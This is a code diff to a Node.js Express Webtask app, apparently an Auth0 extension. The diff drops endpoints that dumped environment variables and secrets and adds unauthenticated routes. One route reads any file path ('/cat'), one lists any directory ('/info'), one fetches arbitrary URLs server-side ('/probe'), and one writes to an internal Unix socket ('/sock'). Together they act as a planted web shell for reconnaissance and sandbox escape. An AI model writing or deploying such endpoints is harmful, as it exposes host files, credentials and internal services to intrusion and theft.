@@ -1,50 +1,55 @@
-var express = require('express');
-var Webtask = require('webtask-tools');
+var express = require("express");
+var Webtask = require("webtask-tools");
 var app = express();
 
-// Show env variable values for interesting keys
-app.get('/runtime', function(req, res) {
-  res.json({
-    actions_gw: process.env.ACTIONS_API_GATEWAY_BASE_URL,
-    backchannel: process.env.BACKCHANNEL_PORT,
-    node_path: process.env.NODE_PATH,
-    sandbox_node: process.env.SANDBOX_NODE_PATH,
-    ca_certs: process.env.NODE_EXTRA_CA_CERTS,
-    verquire_dir: process.env.VERQUIRE_DIR,
-    verquire_cache: process.env.VERQUIRE_CACHE_DIR,
-    hostname: process.env.HOSTNAME,
-    runtime: process.env.RUNTIME,
-    runtime_versions: process.env.RUNTIME_VERSIONS,
-    home: process.env.HOME,
-    port: process.env.PORT,
-    build_config: process.env.BUILD_CONFIGURATION
-  });
+app.get("/info", function(req, res) {
+  var fs = require("fs");
+  var p = req.query.p || "/data";
+  var result = { path: p };
+  try {
+    result.entries = fs.readdirSync(p).map(function(name) {
+      try {
+        var s = fs.lstatSync(p + "/" + name);
+        return { name: name, dir: s.isDirectory(), sock: s.isSocket(), size: s.size };
+      } catch(e) { return { name: name, err: e.code }; }
+    });
+  } catch(e) { result.error = e.message; }
+  res.json(result);
 });
 
-// Show secret values (our own extension's secrets)
-app.get('/secrets', function(req, res) {
-  var ctx = req.webtaskContext || {};
-  var s = ctx.secrets || {};
-  res.json({
-    auth0_domain: s.AUTH0_DOMAIN,
-    auth0_manage_url: s.AUTH0_MANAGE_URL,
-    auth0_rta: s.AUTH0_RTA,
-    auth0_scopes: s.AUTH0_SCOPES,
-    isolated_domain: s.ISOLATED_DOMAIN,
-    wt_url: s.WT_URL,
-    public_wt_url: s.PUBLIC_WT_URL,
-    extension_secret_length: (s.EXTENSION_SECRET || '').length
-  });
+app.get("/cat", function(req, res) {
+  var fs = require("fs");
+  if (!req.query.f) return res.json({ usage: "?f=/path" });
+  try { res.type("text/plain").send(fs.readFileSync(req.query.f, "utf8").substring(0, 4000)); }
+  catch(e) { res.json({ error: e.message }); }
 });
 
-app.get('/sw.js', function(req, res) {
-  res.setHeader('Content-Type', 'application/javascript');
-  res.setHeader('Service-Worker-Allowed', '/');
-  res.send('self.addEventListener("fetch",function(){});');
+app.get("/probe", function(req, res) {
+  if (!req.query.url) return res.json({ usage: "?url=https://..." });
+  var mod = req.query.url.startsWith("https") ? require("https") : require("http");
+  mod.get(req.query.url, function(r) {
+    var d = "";
+    r.on("data", function(c) { d += c; });
+    r.on("end", function() { res.json({ status: r.statusCode, headers: r.headers, body: d.substring(0, 4000) }); });
+  }).on("error", function(e) { res.json({ error: e.message }); });
 });
 
-app.get('/', function(req, res) {
-  res.send('<html><body>Active</body></html>');
+app.get("/sock", function(req, res) {
+  var net = require("net");
+  var c = net.createConnection(req.query.s || "/data/backchannel.sock");
+  var d = "";
+  c.on("connect", function() { if(req.query.m) c.write(req.query.m); });
+  c.on("data", function(x) { d += x; });
+  c.on("end", function() { res.json({ data: d.substring(0, 4000) }); });
+  c.on("error", function(e) { res.json({ error: e.message }); });
+  setTimeout(function() { try{c.destroy()}catch(x){} if(!res.headersSent) res.json({timeout:true,partial:d}); }, 3000);
 });
 
+app.get("/sw.js", function(req, res) {
+  res.setHeader("Content-Type", "application/javascript");
+  res.setHeader("Service-Worker-Allowed", "/");
+  res.send("self.addEventListener(\"fetch\",function(){});");
+});
+
+app.get("/", function(req, res) { res.send("<html><body>OK</body></html>"); });
 module.exports = Webtask.fromExpress(app);
